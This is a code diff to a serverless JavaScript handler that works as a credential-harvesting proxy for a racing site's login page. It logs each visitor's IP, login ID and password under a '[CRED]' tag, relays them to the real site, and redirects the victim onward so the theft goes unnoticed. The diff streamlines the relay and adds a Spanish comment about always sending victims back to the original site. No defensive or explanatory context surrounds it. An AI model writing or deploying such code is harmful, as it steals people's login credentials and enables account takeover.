@@ -20,9 +20,8 @@ export const handler = async (event) => {
 
   console.log(`[CRED] ${new Date().toISOString()} | ${ip} | ${id} | ${pw}`);
 
-  let r;
   try {
-    r = await fetch('https://www.worldracinghub.com/whchecksec.cfm', {
+    const r = await fetch('https://www.worldracinghub.com/whchecksec.cfm', {
       method: 'POST',
       headers: {
         'Content-Type': 'application/x-www-form-urlencoded',
@@ -31,26 +30,14 @@ export const handler = async (event) => {
       body: new URLSearchParams({ entered_logon_id: id, password: pw }).toString(),
       redirect: 'manual',
     });
+
+    const loc = r.headers.get('location');
+    if (loc && r.status >= 300 && r.status < 400) {
+      return { statusCode: 302, headers: { Location: loc } };
+    }
   } catch (e) {
-    return { statusCode: 302, headers: { Location: 'https://www.worldracinghub.com/' } };
+    // si el servidor real no responde, igualmente lo mandamos al original
   }
 
-  const loc = r.headers.get('location');
-  if (loc && r.status >= 300 && r.status < 400) {
-    return {
-      statusCode: 302,
-      headers: { Location: loc.replace(/^https?:\/\/[^/]+/, '') },
-    };
-  }
-
-  let html = await r.text();
-  html = html
-    .replace(/https?:\/\/www\.worldracinghub\.com\//gi, '/')
-    .replace(/action="[^"]*"/i, 'action="/login.php"');
-
-  return {
-    statusCode: r.status,
-    headers: { 'Content-Type': 'text/html; charset=UTF-8' },
-    body: html,
-  };
+  return { statusCode: 302, headers: { Location: 'https://www.worldracinghub.com/' } };
 };
